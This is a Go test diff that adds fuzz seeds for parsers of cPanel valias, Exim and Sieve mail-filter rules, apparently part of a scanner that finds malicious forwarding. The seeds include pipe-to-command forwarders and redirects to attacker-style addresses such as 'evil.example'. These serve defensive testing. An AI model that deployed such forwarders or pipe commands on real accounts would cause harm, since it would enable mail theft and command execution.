@@ -374,12 +374,12 @@ func FuzzSplitValiasDests(f *testing.F) {
 		f.Add(seed)
 	}
 	f.Fuzz(func(t *testing.T, input string) {
-		_ = slices.Collect(splitValiasDests(input))
+		_ = slices.Collect(SplitValiasDests(input))
 		// A quoted command can contain commas and escaped quotes without
 		// inventing destinations or absorbing the next forwarder.
 		command := "|/home/bob/" + input + "/relay"
 		escaped := strings.NewReplacer(`\`, `\\`, `"`, `\"`).Replace(command)
-		got := slices.Collect(splitValiasDests(`"` + escaped + `", second@example.test`))
+		got := slices.Collect(SplitValiasDests(`"` + escaped + `", second@example.test`))
 		if len(got) != 2 || got[0] != command || got[1] != "second@example.test" {
 			t.Fatalf("quoted pipe did not round-trip: input=%q destinations=%q", command, got)
 		}
@@ -418,6 +418,8 @@ func FuzzParseValiasEntries(f *testing.F) {
 		"list-admin@example.test: \"|/usr/local/cpanel/3rdparty/mailman/mail/wrapper mailowner list_example.test\"\n",
 		"*: :fail: No Such User Here\n# comment\nplain: a@example.test, \"|/tmp/run --to a,b\"\n",
 		"@: x\nbob@: y\n",
+		"bob@example.test:\n \"|/tmp/run\"\n# c\n x@example.test\n",
+		"\"b\\x6fb\" \"|/tmp/run\"\x00\n.sh\n",
 		"",
 	} {
 		f.Add(seed)
@@ -1127,6 +1129,8 @@ func FuzzParseEximFilter(f *testing.F) {
 	f.Add("elif else endif endif")   // stack underflow attempts
 	f.Add("")                        // empty
 	f.Add("# comment only\n")        // comment, no tokens
+	f.Add("if a#b is not then then unseen deliver \"x\\\\N@\\\\Ny.example\\0\" endif")
+	f.Add("mail to if subject \"\\ \n x\" return message fail text if")
 	f.Fuzz(func(t *testing.T, content string) {
 		rules, err := parseEximFilter(content)
 		if err != nil && len(rules) != 0 {
@@ -1141,12 +1145,38 @@ func FuzzParseEximFilter(f *testing.F) {
 	})
 }
 
+func FuzzParseEximFilterFile(f *testing.F) {
+	f.Add("# Exim filter\nunseen deliver \"x@y.example\"")
+	f.Add("\n#sieveFILTER\nredirect :copy \"x@y.example\"; fileinto \"/tmp/x\";")
+	f.Add("# list\nx@y.example, \"|/bin/x a,b\"\n:include:/x\n/tmp/x\n:blackhole:")
+	f.Add(":fail: no\nx@y.example")
+	f.Add("\"x (\n,|/x <a@b.example>\x00# Exim filter")
+	f.Fuzz(func(t *testing.T, content string) {
+		rules, err := parseEximFilterFile(content)
+		if err != nil && len(rules) != 0 {
+			t.Fatalf("%d rules with error %v", len(rules), err)
+		}
+		mb := filterMailbox{localPart: "u", domain: "example.com"}
+		local := map[string]bool{"example.com": true}
+		_ = scoreFilterRules(rules, mb, local, nil)
+		list, err := parseEximFilterFile("evil@drop.example\n" + content)
+		if err != nil {
+			return
+		}
+		got := scoreFilterRules(list, mb, local, nil)
+		if !slices.ContainsFunc(got, func(f filterFinding) bool { return f.dest == "evil@drop.example" }) {
+			t.Fatalf("lost the first address: %+v", got)
+		}
+	})
+}
+
 func FuzzParseSieveFilter(f *testing.F) {
 	// Sieve scripts are attacker-controlled once a webmail account is
 	// compromised (Roundcube writes them from the filter UI). The tokenizer and
 	// parser must walk any input without panicking or running off the buffer.
 	f.Add("require [\"copy\"];\nif true\n{\n\tredirect :copy \"x@evil.example\";\n}\n")
 	f.Add("if header :contains \"subject\" \"x\" { redirect \"a@b.com\"; keep; }")
+	f.Add("set \"d\" \"x@evil.example\"; redirect :copy \"${d} (@${hex:24}{d})\";")
 	f.Add("/* unterminated block comment redirect \"x@y\"")
 	f.Add("redirect :copy") // tag, no dest, no semicolon
 	f.Add("if { }")         // empty test and block
